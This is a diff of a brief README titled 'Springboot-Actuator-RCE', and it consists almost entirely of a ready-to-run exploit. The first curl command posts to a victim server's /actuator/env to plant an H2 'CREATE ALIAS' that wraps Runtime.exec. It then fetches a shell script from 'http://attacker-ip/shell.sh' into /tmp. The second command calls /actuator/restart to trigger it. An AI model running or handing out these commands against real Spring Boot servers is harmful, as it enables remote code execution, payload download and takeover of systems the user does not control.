@@ -1,6 +1,6 @@
 # Springboot-Actuator-RCE
 
-1. curl -X 'POST' -H 'Content-Type: application/json' -H 'x-9ad42dea0356cb04: 172.16.0.21' --data-binary $'{\"name\":\"spring.datasource.hikari.connection-test-query\",\"value\":\"CREATE ALIAS EXEC AS CONCAT(\'String shellexec(String cmd) throws java.io.IOException { java.util.Scanner s = new\',\' java.util.Scanner(Runtime.getRun\',\'time().exec(cmd).getInputStream()); if (s.hasNext()) {return s.next();} throw new IllegalArgumentException(); }\');CALL EXEC(\'wget http://attacker-ip/shell.sh -O /tmp/shell.sh\');\"}' "https://victim-server/actuator/env" -k
+    curl -X 'POST' -H 'Content-Type: application/json' -H 'x-9ad42dea0356cb04: 172.16.0.21' --data-binary $'{\"name\":\"spring.datasource.hikari.connection-test-query\",\"value\":\"CREATE ALIAS EXEC AS CONCAT(\'String shellexec(String cmd) throws java.io.IOException { java.util.Scanner s = new\',\' java.util.Scanner(Runtime.getRun\',\'time().exec(cmd).getInputStream()); if (s.hasNext()) {return s.next();} throw new IllegalArgumentException(); }\');CALL EXEC(\'wget http://attacker-ip/shell.sh -O /tmp/shell.sh\');\"}' "https://victim-server/actuator/env" -k
 
 
 2. curl -X POST https://victim-server/actuator/restart/
